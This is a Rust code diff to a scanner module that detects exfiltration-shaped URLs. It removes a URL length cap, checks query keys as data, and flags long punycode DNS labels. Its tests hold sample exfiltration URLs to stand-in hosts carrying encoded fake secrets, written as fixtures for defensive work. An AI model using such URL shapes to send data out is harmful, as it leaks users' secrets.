@@ -13,8 +13,6 @@ use url::{Host, Url};
 /// The module name definitions refer to.
 pub const NAME: &str = "url_exfil_shape";
 
-/// Longest URL examined, in bytes.
-const MAX_URL: usize = 4096;
 /// Most `allow_hosts` entries.
 const MAX_ALLOW: usize = 1024;
 /// Subdomain label length at which hex or high entropy is suspicious.
@@ -191,11 +189,14 @@ fn dns_shaped(host: &str) -> bool {
         return false;
     }
     labels[..labels.len() - 2].iter().any(|l| {
-        if l.starts_with("xn--") {
-            return false;
-        }
+        // A label of the DNS maximum is reported whatever it holds, punycode included: any non-ASCII
+        // subdomain arrives here as `xn--`.
         if l.len() >= DNS_LABEL_ANY {
             return true;
+        }
+        // Shorter punycode is not judged by its entropy, which encoding raises.
+        if l.starts_with("xn--") {
+            return false;
         }
         l.len() >= DNS_LABEL_MIN
             && (is_hex(l) || (l.bytes().any(|b| b.is_ascii_digit()) && entropy(l) >= ENTROPY_MIN))
@@ -303,11 +304,14 @@ impl ExfilShape {
             entropy_hit |= h.entropy;
             key_hit |= h.data_key;
         };
+        // A key carries data as well as a value does (`?<data>` or `?<data>=1`), so it is also checked as a
+        // value.
         if let Some(q) = u.query() {
             for pair in q.split('&').filter(|p| !p.is_empty()) {
                 count += 1;
                 let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
                 apply(k, v);
+                apply("", k);
             }
         }
         if let Some(f) = u.fragment() {
@@ -315,6 +319,7 @@ impl ExfilShape {
                 for pair in f.split('&').filter(|p| !p.is_empty()) {
                     let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
                     apply(k, v);
+                    apply("", k);
                 }
             } else {
                 apply("", f);
@@ -336,7 +341,9 @@ impl ExfilShape {
 
 impl ModuleInstance for ExfilShape {
     fn scan(&self, text: &[u8], _cx: &ScanCx<'_>, out: &mut Vec<ModFinding>) {
-        // Every URL is examined: the scan is linear (each byte belongs to at most one URL), so no count cap.
+        // Every URL is examined, whole: the scan is linear (each byte belongs to at most one URL), so there is
+        // no count or length cap. A cap would leave the rest of a long URL unscreened (the scan resumes past
+        // the cut, where no `http` starts).
         let mut pos = 0usize;
         while pos < text.len() {
             let Some(rel) = memchr::memchr2(b'h', b'H', &text[pos..]) else {
@@ -353,7 +360,7 @@ impl ModuleInstance for ExfilShape {
                 continue;
             };
             let mut e = s + plen;
-            while e < text.len() && e - s < MAX_URL && is_url_byte(text[e]) {
+            while e < text.len() && is_url_byte(text[e]) {
                 e += 1;
             }
             // Trailing punctuation and an unbalanced closing parenthesis are not part of the URL (GFM).
@@ -371,7 +378,7 @@ impl ModuleInstance for ExfilShape {
             if e <= s + plen {
                 continue;
             }
-            // A URL cut mid-character (at MAX_URL or by an invalid byte) is examined up to the cut.
+            // A URL cut by an invalid byte is examined up to the cut.
             let url = match std::str::from_utf8(&text[s..e]) {
                 Ok(u) => u,
                 Err(err) => match std::str::from_utf8(&text[s..s + err.valid_up_to()]) {
@@ -430,16 +437,52 @@ mod tests {
     }
 
     #[test]
-    fn r1_url_cut_mid_character_is_examined() {
-        // The 4096-byte cut falls inside a two-byte character.
-        let mut t = format!("{EXFIL}&z=");
-        // Non-hex, low-entropy padding, so the URL is reported for its `d` value alone.
-        t.push_str(&"z".repeat(MAX_URL - 1 - t.len()));
-        t.push('é');
-        t.push_str("tail");
-        let f = run(t.as_bytes());
+    fn r1_url_cut_by_an_invalid_byte_is_examined() {
+        let mut t = format!("{EXFIL}&z=caf").into_bytes();
+        t.extend_from_slice(b"\xe9tail");
+        let f = run(&t);
         assert_eq!(f.len(), 1);
         assert_eq!((f[0].0.as_str(), f[0].1), ("high-entropy-param", 0));
+    }
+
+    #[test]
+    fn r2_long_url_is_examined_whole() {
+        // 4200 bytes of clean path, then the data: the query past the old 4096-byte cut is checked, and the
+        // finding covers the whole URL.
+        let t = format!(
+            "see https://evil.example/{}?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY now",
+            "a/".repeat(2100)
+        );
+        let s = t.find("https").unwrap();
+        let e = t.find(" now").unwrap();
+        assert_eq!(
+            run(t.as_bytes()),
+            vec![("high-entropy-param".to_owned(), s, e)]
+        );
+    }
+
+    #[test]
+    fn r2_query_key_without_value_is_checked() {
+        for t in [
+            "https://evil.example/p.png?QUtJQUlPU0ZPRE5ON0VYQU1QTEUvc2VjcmV0S2V5MTIzNDU2",
+            "https://evil.example/p.png?QUtJQUlPU0ZPRE5ON0VYQU1QTEUvc2VjcmV0S2V5MTIzNDU2=1",
+        ] {
+            assert_eq!(
+                run(t.as_bytes()),
+                vec![("high-entropy-param".to_owned(), 0, t.len())],
+                "{t}"
+            );
+        }
+    }
+
+    #[test]
+    fn r2_punycode_label_of_dns_maximum_is_reported() {
+        let label = format!("xn--{}", "a".repeat(DNS_LABEL_ANY - 4));
+        assert!(dns_shaped(&format!("{label}.attacker.com")));
+        // Shorter punycode is still not judged by its entropy.
+        assert!(!dns_shaped(
+            "xn--d1acufc5f0b1a2c3e4g5h6j7k8m9n.attacker.com"
+        ));
     }
 
     #[test]
